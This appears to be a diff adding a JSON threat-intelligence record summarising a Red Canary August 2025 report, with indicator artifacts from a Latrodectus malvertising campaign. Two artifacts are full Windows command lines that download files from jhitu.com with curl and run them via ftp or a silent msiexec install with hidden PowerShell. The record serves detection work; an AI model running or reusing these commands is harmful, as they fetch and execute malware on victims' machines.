@@ -1,0 +1,34 @@
+{
+ "id": "2025-08-21-red-canary-intelligence-insights-august-2025",
+ "source": "red-canary",
+ "sourceName": "Red Canary",
+ "title": "Intelligence Insights: August 2025",
+ "url": "https://redcanary.com/blog/threat-intelligence/intelligence-insights-august-2025/",
+ "published": "2025-08-21",
+ "summary": "Precursors get preempted and NetSupport Manager gets promoted in this month’s edition of Intelligence Insights",
+ "techniques": [],
+ "cves": [],
+ "queries": [],
+ "artifacts": [
+  {
+   "kind": "file",
+   "platform": "windows",
+   "raw": "C:\\WINDOWS\\system32\\cmd.exe",
+   "section": "Latrodectus latches onto malicious ads"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "'C:\\WINDOWS\\system32\\cmd.exe' /i /c cd C:\\Users\\username && curl.exe --proto-default httP -L -o 'dcf.log' jhitu.com/obs.php && ftp -s:dcf.log && service : 7818",
+   "program": "cmd.exe",
+   "section": "Latrodectus latches onto malicious ads"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "C:\\WINDOWS\\system32\\cmd.exe /C cmd /c cd %appdata% && curl.exe --proto-default httP -L -o open.msi jhitu.com/index.php && msiexec /i open.msi /qn & powershell -w h -c exit",
+   "program": "cmd.exe",
+   "section": "Latrodectus latches onto malicious ads"
+  }
+ ]
+}
